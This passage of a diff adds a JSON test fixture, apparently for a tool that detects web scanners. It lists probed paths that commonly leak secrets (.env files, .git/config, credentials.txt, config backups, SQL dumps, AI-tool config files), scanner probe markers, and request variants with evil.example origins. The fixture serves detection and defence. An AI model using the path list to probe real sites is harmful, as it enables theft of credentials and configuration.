+			"hash": "365cd0d131599acc46c315965c7ca3d257beb536cd2e332f36a9d844494627b2",
+			"date": "Wed, 22 Apr 2026 10:55:56 GMT",
+			"length": 195
+		},
+		{
+			"secret": "553295e4b848bee781c30a0c86a5b731330806eaaca214de195e48761b8a61ee",
+			"address": "2001:db8:1:2::",
+			"path": "/shop/.env",
+			"name": "/.env",
+			"hash": "8fc747e09faf40a7e882466ef76f98531f5a847df5e17c5ec9fe3d96973e73b0",
+			"date": "Tue, 19 May 2026 03:00:29 GMT",
+			"length": 389
+		},
+		{
+			"secret": "553295e4b848bee781c30a0c86a5b731330806eaaca214de195e48761b8a61ee",
+			"address": "0.0.0.1",
+			"path": "/staff/old-panels",
+			"name": "",
+			"hash": "",
+			"date": "",
+			"length": 0
+		},
+		{
+			"secret": "fd0fe62cd20e6923c737ebc8ddf03e8fa25cf201c3b5fbf15659ab22a3a08d7c",
+			"address": "203.0.113.9",
+			"path": "/.git/config",
+			"name": "/.git/config",
+			"hash": "7068dd44938705533e19a168430dbd3c781ac5f283a71491da79426de172eee9",
+			"date": "Fri, 28 Aug 2026 12:31:22 GMT",
+			"length": 342
+		},
+		{
+			"secret": "fd0fe62cd20e6923c737ebc8ddf03e8fa25cf201c3b5fbf15659ab22a3a08d7c",
+			"address": "2001:db8:1:2::",
+			"path": "/staff/old-panel",
+			"name": "/staff/old-panel",
+			"hash": "288633c1a570dc52faccde0ed7e5250c1b7aee8c5144b3ed1b4ee339c96c061f",
+			"date": "",
+			"length": 400
+		},
+		{
+			"secret": "fd0fe62cd20e6923c737ebc8ddf03e8fa25cf201c3b5fbf15659ab22a3a08d7c",
+			"address": "0.0.0.1",
+			"path": "/openapi.json",
+			"name": "/openapi.json",
+			"hash": "b0292b0e4b05acac1a2e4b5afdcececd26fcdb676c3a37250c2d8a3f280471f9",
+			"date": "Wed, 17 Jun 2026 13:35:36 GMT",
+			"length": 639
+		},
+		{
+			"secret": "fd0fe62cd20e6923c737ebc8ddf03e8fa25cf201c3b5fbf15659ab22a3a08d7c",
+			"address": "203.0.113.9",
+			"path": "/credentials.txt",
+			"name": "/credentials.txt",
+			"hash": "07535222d1a61ea3c0f7be749e3d979a8f958020798aeb6ecb75d6b471218536",
+			"date": "Mon, 06 Jul 2026 17:31:53 GMT",
+			"length": 107
+		},
+		{
+			"secret": "fd0fe62cd20e6923c737ebc8ddf03e8fa25cf201c3b5fbf15659ab22a3a08d7c",
+			"address": "2001:db8:1:2::",
+			"path": "/storage/logs/laravel.log",
+			"name": "/storage/logs/laravel.log",
+			"hash": "dacda27713e8e71273b7e44e07f7232d457ea0de05b8d4a70a0c79a4f4e36f44",
+			"date": "Tue, 14 Apr 2026 06:08:48 GMT",
+			"length": 237
+		},
+		{
+			"secret": "fd0fe62cd20e6923c737ebc8ddf03e8fa25cf201c3b5fbf15659ab22a3a08d7c",
+			"address": "0.0.0.1",
+			"path": "/actuator/env",
+			"name": "/actuator/env",
+			"hash": "6d18f75c1e58073c2b29249846e321ecfd9d6d3aae3f2d0c7b054d08f103cda5",
+			"date": "Sat, 30 May 2026 15:56:44 GMT",
+			"length": 312
+		},
+		{
+			"secret": "fd0fe62cd20e6923c737ebc8ddf03e8fa25cf201c3b5fbf15659ab22a3a08d7c",
+			"address": "203.0.113.9",
+			"path": "/a/b/.git/config",
+			"name": "/.git/config",
+			"hash": "b6ae93f9f10cd6f0827477f3c6cfb1ef4e64c4c2190a06fd05027cc305511bc5",
+			"date": "Fri, 26 Jun 2026 11:23:22 GMT",
+			"length": 342
+		},
+		{
+			"secret": "fd0fe62cd20e6923c737ebc8ddf03e8fa25cf201c3b5fbf15659ab22a3a08d7c",
+			"address": "2001:db8:1:2::",
+			"path": "/index.html",
+			"name": "",
+			"hash": "",
+			"date": "",
+			"length": 0
+		},
+		{
+			"secret": "c03a8b8fb97996492099484e49f1ebe4cb6f10cd2ca37ae70920e70c1a14c0d3",
+			"address": "2001:db8:1:2::",
+			"path": "/.env",
+			"name": "/.env",
+			"hash": "7e07a00885004929d812c9c62acbaed7236edc7725a2059362c26115b6ef3c95",
+			"date": "Sat, 11 Apr 2026 15:46:30 GMT",
+			"length": 386
+		},
+		{
+			"secret": "c03a8b8fb97996492099484e49f1ebe4cb6f10cd2ca37ae70920e70c1a14c0d3",
+			"address": "0.0.0.1",
+			"path": "/.git/HEAD",
+			"name": "/.git/HEAD",
+			"hash": "28d25bf82af4c0e2b72f50959b2beb859e3e60b9630a5e8c603dad4ddb2b6e80",
+			"date": "Sat, 06 Jun 2026 13:07:16 GMT",
+			"length": 21
+		},
+		{
+			"secret": "c03a8b8fb97996492099484e49f1ebe4cb6f10cd2ca37ae70920e70c1a14c0d3",
+			"address": "203.0.113.9",
+			"path": "/.mcp.json",
+			"name": "/.mcp.json",
+			"hash": "1968d6627cd5e53c47efed8e7a051ad7decbf4c9f778121989ca4bbc55c5e5c3",
+			"date": "Sun, 03 May 2026 02:32:41 GMT",
+			"length": 195
+		},
+		{
+			"secret": "c03a8b8fb97996492099484e49f1ebe4cb6f10cd2ca37ae70920e70c1a14c0d3",
+			"address": "2001:db8:1:2::",
+			"path": "/swagger.json",
+			"name": "/swagger.json",
+			"hash": "a12db4f1ab85e3c91f8df80e379a44bf562f15388d5f98ca8d25f05e748f1b31",
+			"date": "Thu, 12 Mar 2026 15:26:17 GMT",
+			"length": 404
+		},
+		{
+			"secret": "c03a8b8fb97996492099484e49f1ebe4cb6f10cd2ca37ae70920e70c1a14c0d3",
+			"address": "0.0.0.1",
+			"path": "/wp-config.php.old",
+			"name": "/wp-config.php.old",
+			"hash": "8f1b1847e2dfb675e75a63edaeb928413979de677ab124c2f8254ebdcb16fa15",
+			"date": "Mon, 27 Apr 2026 11:11:00 GMT",
+			"length": 267
+		},
+		{
+			"secret": "c03a8b8fb97996492099484e49f1ebe4cb6f10cd2ca37ae70920e70c1a14c0d3",
+			"address": "203.0.113.9",
+			"path": "/.env.local",
+			"name": "/.env.local",
+			"hash": "ed9e55b8d7a84940c022b217d6fae87e9d0c62324fcbc9cd475061b43ed6a8a4",
+			"date": "Sun, 07 Jun 2026 07:12:42 GMT",
+			"length": 142
+		},
+		{
+			"secret": "c03a8b8fb97996492099484e49f1ebe4cb6f10cd2ca37ae70920e70c1a14c0d3",
+			"address": "2001:db8:1:2::",
+			"path": "/application.properties",
+			"name": "/application.properties",
+			"hash": "4bee34f6a89133b4bdf50f67ed14c7fc025480c89b3fb0f0cd35d8af23fe7003",
+			"date": "Sat, 21 Feb 2026 09:43:27 GMT",
+			"length": 187
+		},
+		{
+			"secret": "c03a8b8fb97996492099484e49f1ebe4cb6f10cd2ca37ae70920e70c1a14c0d3",
+			"address": "0.0.0.1",
+			"path": "/x/backup.sql",
+			"name": "",
+			"hash": "",
+			"date": "",
+			"length": 0
+		},
+		{
+			"secret": "1fe700bc3cb6885eb37de560ff2965c688bc3b0aee78780187a585fb0c45ec71",
+			"address": "203.0.113.9",
+			"path": "/.env.production",
+			"name": "/.env.production",
+			"hash": "932ebea06a7d19c29f0c748791686059ff54a2f4fa4f5aca824604b80cc2f12d",
+			"date": "Sun, 14 Jun 2026 11:14:34 GMT",
+			"length": 404
+		},
+		{
+			"secret": "1fe700bc3cb6885eb37de560ff2965c688bc3b0aee78780187a585fb0c45ec71",
+			"address": "2001:db8:1:2::",
+			"path": "/backup.sql",
+			"name": "/backup.sql",
+			"hash": "57f07ff59b8ddd6e996e198607d4db08366175d2deb1006426c4608fd937249f",
+			"date": "Wed, 08 Apr 2026 11:07:01 GMT",
+			"length": 339
+		},
+		{
+			"secret": "1fe700bc3cb6885eb37de560ff2965c688bc3b0aee78780187a585fb0c45ec71",
+			"address": "0.0.0.1",
+			"path": "/.cursor/mcp.json",
+			"name": "/.cursor/mcp.json",
+			"hash": "e3891597467beddcefc11bb3e5cf403f4a201f4378180d0e440a1a963a4ef82f",
+			"date": "Tue, 26 May 2026 11:22:53 GMT",
+			"length": 165
+		},
+		{
+			"secret": "1fe700bc3cb6885eb37de560ff2965c688bc3b0aee78780187a585fb0c45ec71",
+			"address": "203.0.113.9",
+			"path": "/docker-compose.yml",
+			"name": "/docker-compose.yml",
+			"hash": "647518ccfff8cb45c6c6ace2c42948137b7315dd1023a8212c682893b3b028a9",
+			"date": "Wed, 11 Mar 2026 19:16:59 GMT",
+			"length": 322
+		},
+		{
+			"secret": "1fe700bc3cb6885eb37de560ff2965c688bc3b0aee78780187a585fb0c45ec71",
+			"address": "2001:db8:1:2::",
+			"path": "/wp-content/debug.log",
+			"name": "/wp-content/debug.log",
+			"hash": "96d51b2af5f0da42143d56d95987a6521ddbb10ccefcc560a85ace8fed176a3b",
+			"date": "Mon, 11 May 2026 17:59:30 GMT",
+			"length": 302
+		},
+		{
+			"secret": "1fe700bc3cb6885eb37de560ff2965c688bc3b0aee78780187a585fb0c45ec71",
+			"address": "0.0.0.1",
+			"path": "/config/production.json",
+			"name": "/config/production.json",
+			"hash": "7db5df144768820bf1f596a7d996ba579bb629fa2f06472192ec089c659e7fd1",
+			"date": "Wed, 04 Mar 2026 00:20:48 GMT",
+			"length": 186
+		},
+		{
+			"secret": "1fe700bc3cb6885eb37de560ff2965c688bc3b0aee78780187a585fb0c45ec71",
+			"address": "203.0.113.9",
+			"path": "/appsettings.Production.json",
+			"name": "/appsettings.Production.json",
+			"hash": "f21c993a22ca183c5fd69f9634a81a07f2f77f782b46112d83e917a125d3f1ae",
+			"date": "Thu, 28 May 2026 07:41:33 GMT",
+			"length": 230
+		},
+		{
+			"secret": "1fe700bc3cb6885eb37de560ff2965c688bc3b0aee78780187a585fb0c45ec71",
+			"address": "2001:db8:1:2::",
+			"path": "/staff/old-panel/users",
+			"name": "/staff/old-panel",
+			"hash": "ec6cd1ed39cab90b6fb4bd51d9682fe95569ad673d8cc6d09b64904b427a3e6f",
+			"date": "",
+			"length": 396
+		},
+		{
+			"secret": "12d4bb3da5785963f27f012db3f9a453d0c420e3952bc9516631e7348fcbeda4",
+			"address": "0.0.0.1",
+			"path": "/.env.backup",
+			"name": "/.env.backup",
+			"hash": "697a856d7ea479f4539cab9f92882de36dd596298fad1fda6c4fb9fe60a1283c",
+			"date": "Wed, 12 Aug 2026 19:59:57 GMT",
+			"length": 385
+		},
+		{
+			"secret": "12d4bb3da5785963f27f012db3f9a453d0c420e3952bc9516631e7348fcbeda4",
+			"address": "203.0.113.9",
+			"path": "/wp-config.php.bak",
+			"name": "/wp-config.php.bak",
+			"hash": "9361a0d200ab1ec6608e58b4e687b9c7787d793f926b0d0d3e574d591e01b159",
+			"date": "Tue, 14 Apr 2026 04:00:41 GMT",
+			"length": 172
+		},
+		{
+			"secret": "12d4bb3da5785963f27f012db3f9a453d0c420e3952bc9516631e7348fcbeda4",
+			"address": "2001:db8:1:2::",
+			"path": "/.claude/settings.local.json",
+			"name": "/.claude/settings.local.json",
+			"hash": "a24f43425f705b17c99c33c45dc66ff6419c941995bc2eac368553352145736f",
+			"date": "Fri, 17 Jul 2026 21:47:30 GMT",
+			"length": 183
+		},
+		{
+			"secret": "12d4bb3da5785963f27f012db3f9a453d0c420e3952bc9516631e7348fcbeda4",
+			"address": "0.0.0.1",
+			"path": "/dump.sql",
+			"name": "/dump.sql",
+			"hash": "da928d41ede26958be3c85dd78a3cf62ad076462d4ddc5c2d5bb49566cf07efc",
+			"date": "Wed, 04 Mar 2026 23:40:28 GMT",
+			"length": 262
+		},
+		{
+			"secret": "12d4bb3da5785963f27f012db3f9a453d0c420e3952bc9516631e7348fcbeda4",
+			"address": "203.0.113.9",
+			"path": "/config.php.bak",
+			"name": "/config.php.bak",
+			"hash": "ced8dad13aa04bb632ecca74fa7cc44f00d73818d564c9ee4f8e3cd1c402c595",
+			"date": "Fri, 10 Jul 2026 03:19:16 GMT",
+			"length": 187
+		},
+		{
+			"secret": "12d4bb3da5785963f27f012db3f9a453d0c420e3952bc9516631e7348fcbeda4",
+			"address": "2001:db8:1:2::",
+			"path": "/local_settings.py",
+			"name": "/local_settings.py",
+			"hash": "b5ec1d0b759ad95ed11c056f3b925fd8275cb54c9dd1fd88f657a5bfc93cc2be",
+			"date": "Wed, 22 Jul 2026 18:03:52 GMT",
+			"length": 202
+		},
+		{
+			"secret": "12d4bb3da5785963f27f012db3f9a453d0c420e3952bc9516631e7348fcbeda4",
+			"address": "0.0.0.1",
+			"path": "/shop/.env",
+			"name": "/.env",
+			"hash": "6969e615c9560fd243896f40d4c430b947f559996d3ac076f5149a6f1e10592f",
+			"date": "Mon, 16 Feb 2026 00:03:48 GMT",
+			"length": 385
+		},
+		{
+			"secret": "12d4bb3da5785963f27f012db3f9a453d0c420e3952bc9516631e7348fcbeda4",
+			"address": "203.0.113.9",
+			"path": "/staff/old-panels",
+			"name": "",
+			"hash": "",
+			"date": "",
+			"length": 0
+		},
+		{
+			"secret": "bc0b79004a37e113c331688868f23f647b7e81c088de5d521a03a2c66a55b28c",
+			"address": "2001:db8:1:2::",
+			"path": "/.git/config",
+			"name": "/.git/config",
+			"hash": "49a8e5d93415509da544847d7e390180ca20f951e3976199ec49c00d47b0ea14",
+			"date": "Sat, 21 Mar 2026 19:18:18 GMT",
+			"length": 334
+		},
+		{
+			"secret": "bc0b79004a37e113c331688868f23f647b7e81c088de5d521a03a2c66a55b28c",
+			"address": "0.0.0.1",
+			"path": "/staff/old-panel",
+			"name": "/staff/old-panel",
+			"hash": "38cd70b027330cdb970770dfcb86296cb0f435091aab9316f618168cc131eae0",
+			"date": "",
+			"length": 402
+		},
+		{
+			"secret": "bc0b79004a37e113c331688868f23f647b7e81c088de5d521a03a2c66a55b28c",
+			"address": "203.0.113.9",
+			"path": "/openapi.json",
+			"name": "/openapi.json",
+			"hash": "67f9b0a00db9c46687fbe69832f8e2946e48fd00b61750a346d6d7d7d0706c34",
+			"date": "Thu, 28 May 2026 16:42:55 GMT",
+			"length": 645
+		},
+		{
+			"secret": "bc0b79004a37e113c331688868f23f647b7e81c088de5d521a03a2c66a55b28c",
+			"address": "2001:db8:1:2::",
+			"path": "/credentials.txt",
+			"name": "/credentials.txt",
+			"hash": "993800aa1f585ca146669c92b6231fd8a5c2b12b3fd8c90e17346be719514988",
+			"date": "Wed, 29 Apr 2026 11:02:44 GMT",
+			"length": 92
+		},
+		{
+			"secret": "bc0b79004a37e113c331688868f23f647b7e81c088de5d521a03a2c66a55b28c",
+			"address": "0.0.0.1",
+			"path": "/storage/logs/laravel.log",
+			"name": "/storage/logs/laravel.log",
+			"hash": "ed0b23220a4da94a88287b14dddfe6812daeecfb70ee11f67b620eb3fe059576",
+			"date": "Sun, 03 May 2026 19:37:39 GMT",
+			"length": 233
+		},
+		{
+			"secret": "bc0b79004a37e113c331688868f23f647b7e81c088de5d521a03a2c66a55b28c",
+			"address": "203.0.113.9",
+			"path": "/actuator/env",
+			"name": "/actuator/env",
+			"hash": "03c8a0224abe10ab07d224e96c24b4ab14225ca84c3e4b59d440b98f344e3f48",
+			"date": "Sun, 01 Mar 2026 19:53:04 GMT",
+			"length": 314
+		},
+		{
+			"secret": "bc0b79004a37e113c331688868f23f647b7e81c088de5d521a03a2c66a55b28c",
+			"address": "2001:db8:1:2::",
+			"path": "/a/b/.git/config",
+			"name": "/.git/config",
+			"hash": "9ad07cb66283c5ed37ad98ef3a70712b7c0847fe0aa3155189420bbe390e52b3",
+			"date": "Sat, 15 Aug 2026 23:51:00 GMT",
+			"length": 334
+		},
+		{
+			"secret": "bc0b79004a37e113c331688868f23f647b7e81c088de5d521a03a2c66a55b28c",
+			"address": "0.0.0.1",
+			"path": "/index.html",
+			"name": "",
+			"hash": "",
+			"date": "",
+			"length": 0
+		}
+	],
+	"probes": [
+		{
+			"address": "/",
+			"headers": null,
+			"mark": "",
+			"tool": ""
+		},
+		{
+			"address": "/zzz-Nonexistent-1",
+			"headers": null,
+			"mark": "zzz-nonexistent",
+			"tool": "ARTEX"
+		},
+		{
+			"address": "/?dmcb=dm1",
+			"headers": null,
+			"mark": "dmcb=dm1",
+			"tool": "Darkmoon"
+		},
+		{
+			"address": "/",
+			"headers": {
+				"X-Artx-Key": "1"
+			},
+			"mark": "X-Artx-Key",
+			"tool": "ARTEX"
+		},
+		{
+			"address": "/",
+			"headers": {
+				"X-Clpz-El": "1"
+			},
+			"mark": "X-Clpz-El",
+			"tool": "CLPZ"
+		},
+		{
+			"address": "/clpz-probe",
+			"headers": null,
+			"mark": "clpz-probe",
+			"tool": "CLPZ"
+		}
+	],
+	"requests": [
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {},
+			"program": true,
+			"own": true,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {},
+			"program": true,
+			"own": true,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"User-Agent": "curl/8"
+			},
+			"program": true,
+			"own": true,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"User-Agent": "curl/8"
+			},
+			"program": true,
+			"own": true,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": true,
+			"own": true,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": true,
+			"own": true,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Accept-Language": "pl",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": true,
+			"own": true,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Accept-Language": "pl",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": true,
+			"own": true,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Accept-Language": "pl",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Accept-Language": "pl",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Accept-Language": "pl",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Accept-Language": "pl",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Accept-Language": "pl",
+				"Sec-Fetch-Dest": "document",
+				"Sec-Fetch-Mode": "navigate",
+				"Sec-Fetch-Site": "none",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": true,
+			"linked": false,
+			"tool": false
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Accept-Language": "pl",
+				"Sec-Fetch-Dest": "document",
+				"Sec-Fetch-Mode": "navigate",
+				"Sec-Fetch-Site": "none",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": true,
+			"linked": false,
+			"tool": false
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Accept-Language": "pl",
+				"Sec-Fetch-Dest": "document",
+				"Sec-Fetch-Mode": "navigate",
+				"Sec-Fetch-Site": "none",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": true,
+			"linked": false,
+			"tool": false
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Accept-Language": "pl",
+				"Sec-Fetch-Dest": "document",
+				"Sec-Fetch-Mode": "navigate",
+				"Sec-Fetch-Site": "cross-site",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": true,
+			"tool": false
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Accept-Language": "pl",
+				"Sec-Fetch-Dest": "document",
+				"Sec-Fetch-Mode": "navigate",
+				"Sec-Fetch-Site": "cross-site",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": true,
+			"tool": false
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Accept-Language": "pl",
+				"Sec-Fetch-Dest": "document",
+				"Sec-Fetch-Mode": "navigate",
+				"Sec-Fetch-Site": "cross-site",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": true,
+			"tool": false
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Sec-Fetch-Site": "same-site",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": true,
+			"tool": false
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Sec-Fetch-Site": "same-site",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": true,
+			"tool": false
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Sec-Fetch-Site": "same-site",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": true,
+			"tool": false
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Sec-Fetch-Site": "same-origin",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": false
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Sec-Fetch-Site": "same-origin",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": false
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Sec-Fetch-Site": "same-origin",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": false
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Sec-Fetch-Mode": "no-cors",
+				"Sec-Fetch-Site": "none",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": false
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Sec-Fetch-Mode": "no-cors",
+				"Sec-Fetch-Site": "none",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": false
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Sec-Fetch-Mode": "no-cors",
+				"Sec-Fetch-Site": "none",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": false
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Origin": "https://shop.example",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": false
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Origin": "https://shop.example",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": false
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Origin": "https://shop.example",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": false
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Origin": "https://evil.example",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": true,
+			"tool": false
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Origin": "https://evil.example",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": true,
+			"tool": false
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Origin": "https://evil.example",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": true,
+			"tool": false
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Origin": "null",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": true,
+			"tool": false
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Origin": "null",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": true,
+			"tool": false
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Origin": "null",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": true,
+			"tool": false
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Referer": "https://shop.example/a",
+				"User-Agent": "curl/8"
+			},
+			"program": true,
+			"own": true,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Referer": "https://shop.example/a",
+				"User-Agent": "curl/8"
+			},
+			"program": true,
+			"own": true,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Referer": "https://shop.example/a",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Referer": "https://evil.example/",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
